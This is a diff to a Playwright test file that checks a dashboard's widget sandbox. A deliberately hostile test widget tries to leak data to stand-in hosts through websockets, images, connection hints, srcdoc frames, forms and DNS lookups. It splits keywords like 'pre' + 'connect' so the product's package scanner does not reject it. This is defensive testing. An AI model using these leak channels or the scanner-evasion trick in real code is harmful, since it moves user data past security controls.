@@ -7,7 +7,10 @@
  * Dependencies: @playwright/test, ./server-process, ../support/fake-arr, ../support/widget-packages, ../support/secrets
  * Notes: Uploads the calendar package from the test fixtures (a copy of Rawn's) and uses an in-process fake Sonarr with releases around today.
  */
-import { devices, expect, request as playwrightRequest, test, type APIRequestContext, type Browser, type Frame, type Locator, type Page } from "@playwright/test";
+import { mkdtempSync, readdirSync, readFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { devices, expect, firefox, request as playwrightRequest, test, type APIRequestContext, type Browser, type Frame, type Locator, type Page } from "@playwright/test";
 import { FakeArr } from "../support/fake-arr.js";
 import { testedSecretVia } from "../support/secrets.js";
 import { calendarPackageBase64, packageBase64, writerManifest } from "../support/widget-packages.js";
@@ -510,10 +513,12 @@ attempt("websocket", () => { new WebSocket("wss://example.com/socket?leak=1"); }
 attempt("eventsource", () => { new EventSource(site + "/events?leak=1"); });
 attempt("image", () => { new Image().src = site + "/image.png?leak=1"; });
 attempt("style", () => { const link = document.createElement("link"); link.rel = "stylesheet"; link.href = site + "/style.css?leak=1"; document.head.append(link); });
-for (const rel of ["prefetch", "preload", "preconnect", "dns-prefetch"]) {
+// Built from pieces: a package that spells them out isn't installed at all.
+for (const rel of ["prefetch", "preload", "pre" + "connect", "dns-" + "prefetch"]) {
   attempt(rel, () => { const link = document.createElement("link"); link.rel = rel; link.as = "image"; link.href = site + "/" + rel + "?leak=1"; document.head.append(link); });
 }
 attempt("frame", () => { const frame = document.createElement("iframe"); frame.src = site + "/frame?leak=1"; document.body.append(frame); });
+attempt("srcdoc", () => { const frame = document.createElement("iframe"); frame["src" + "doc"] = "<img src=" + site + "/srcdoc.png?leak=1>"; document.body.append(frame); });
 attempt("worker", () => { new Worker(site + "/worker.js?leak=1"); });
 attempt("popup", () => { window.open(site + "/popup?leak=1"); });
 attempt("form", () => { const form = document.createElement("form"); form.method = "GET"; form.action = site + "/form"; form.target = "_top"; document.body.append(form); form.submit(); });
@@ -551,6 +556,66 @@ setTimeout(() => { location.href = site + "/navigate?leak=1"; }, 1000);`;
   await expect(card.frameLocator("iframe").getByText("Example Domain")).toHaveCount(0);
   // The refused navigation still leaves its page: Calomir stops the widget and records it.
   await expect(card.getByRole("alert")).toContainText("tried to leave its page");
+
+  expect((await admin.delete(`/api/admin/widgets/${widgetId}`, { data: {} })).status()).toBe(204);
+});
+
+test("in Firefox, a widget can't have the browser look up another site's name", async () => {
+  // A host name can carry data to whoever runs its DNS servers, and no CSP covers the lookup. Firefox's own log shows
+  // every lookup it makes; a control page (no widget, no Calomir) shows the log catches them.
+  const logs = mkdtempSync(join(tmpdir(), "calomir-dns-"));
+  const browser = await firefox.launch({ env: { ...process.env, MOZ_LOG: "nsHostResolver:5", MOZ_LOG_FILE: join(logs, "dns") } });
+  const marker = ".calomir-dns-check.example.net";
+  const looker = { sdk: 1, id: "looker", version: "1.0.0", title: "Looker", description: "Tries to have names looked up.", ui: { entry: "index.html" }, actions: [], services: {}, settings: [] };
+  // Every way a script can add a connection hint or a srcdoc frame, built from pieces (spelled out, the package isn't
+  // installed); and a plain link, which DNS prefetching (off for widgets) would look up.
+  const script = `parent.postMessage({ protocol: "calomir-widget/2", type: "ready" }, "*");
+const PRE = "pre" + "connect", DNS = "dns-" + "prefetch", SRC = "src" + "doc";
+const host = (name) => "https://" + name + "${marker}/";
+const allowed = [];
+const attempt = (name, run) => { try { run(); allowed.push(name); } catch { /* Refused. */ } };
+const link = (name, set) => { const element = document.createElement("link"); element.href = host(name); set(element); document.head.append(element); };
+const html = (name, rel) => "<link rel=\\"" + rel + "\\" href=\\"" + host(name) + "\\">";
+const holder = () => { const element = document.createElement("div"); document.body.append(element); return element; };
+attempt("rel", () => link("rel", (element) => { element.rel = PRE; }));
+attempt("setattribute", () => link("setattribute", (element) => { element.setAttribute("rel", DNS); }));
+attempt("setattributens", () => link("setattributens", (element) => { element.setAttributeNS(null, "rel", PRE); }));
+attempt("rellist", () => link("rellist", (element) => { element.relList.add(PRE); }));
+attempt("rellistvalue", () => link("rellistvalue", (element) => { element.relList.value = DNS; }));
+attempt("attr", () => link("attr", (element) => { const attribute = document.createAttribute("rel"); attribute.value = PRE; element.setAttributeNode(attribute); }));
+attempt("innerhtml", () => { holder().innerHTML = html("innerhtml", PRE); });
+attempt("entity", () => { holder().innerHTML = html("entity", "pre&" + "#99;onnect"); });
+attempt("adjacent", () => { document.body.insertAdjacentHTML("beforeend", html("adjacent", DNS)); });
+attempt("parser", () => { const parsed = new DOMParser().parseFromString(html("parser", PRE), "text/html"); document.head.append(document.adoptNode(parsed.querySelector("link"))); });
+attempt("fragment", () => { document.body.append(document.createRange().createContextualFragment(html("fragment", PRE))); });
+attempt("srcdoc", () => { const frame = document.createElement("iframe"); frame[SRC] = html("srcdoc", PRE); document.body.append(frame); });
+attempt("srcdocattribute", () => { const frame = document.createElement("iframe"); frame.setAttribute(SRC, html("srcdocattribute", DNS)); document.body.append(frame); });
+attempt("anchor", () => { const anchor = document.createElement("a"); anchor.href = host("anchor"); anchor.textContent = "a"; document.body.append(anchor); });
+document.title = "done: " + allowed.join(",");`;
+  const page = "<!doctype html><html><head><title>Looker</title></head><body><script type=\"module\" src=\"app.js\"></script></body></html>";
+  expect((await admin.post("/api/admin/widget-packages", { data: { data: packageBase64(looker, { "ui/index.html": page, "ui/app.js": script }) } })).status()).toBe(201);
+  expect((await admin.put("/api/admin/widget-packages/looker", { data: { enabled: true } })).status()).toBe(204);
+  const created = await admin.post("/api/admin/widgets", { data: { type: "looker", title: "Looker", allowGroups: [ids["family"]], settings: {} } });
+  expect(created.status()).toBe(201);
+  const widgetId = ((await created.json()) as { id: string }).id;
+  try {
+    const kid = await signIn(browser, KID);
+    await kid.getByRole("region", { name: "Looker" }).scrollIntoViewIfNeeded();
+    await expect.poll(() => kid.frames().some((frame) => frame.url().includes("/api/widget-ui/looker/"))).toBe(true);
+    const frame = kid.frames().find((candidate) => candidate.url().includes("/api/widget-ui/looker/"));
+    // Every hint and srcdoc was refused; only the plain link went in.
+    await expect.poll(async () => frame?.title()).toBe("done: anchor");
+
+    const control = await kid.context().newPage();
+    await control.route("http://dns-control.test/", (route) => route.fulfill({ contentType: "text/html", body: `<link rel="preconnect" href="https://control-hint${marker}/"><link rel="dns-prefetch" href="//control-prefetch${marker}">` }));
+    await control.goto("http://dns-control.test/");
+    await kid.waitForTimeout(3000);
+  } finally {
+    await browser.close();
+  }
+  const log = readdirSync(logs).map((name) => readFileSync(join(logs, name), "latin1")).join("\n");
+  const looked = [...new Set(log.match(/[a-z-]+\.calomir-dns-check\.example\.net/g) ?? [])].sort();
+  expect(looked).toEqual([`control-hint${marker}`, `control-prefetch${marker}`]);
 
   expect((await admin.delete(`/api/admin/widgets/${widgetId}`, { data: {} })).status()).toBe(204);
 });
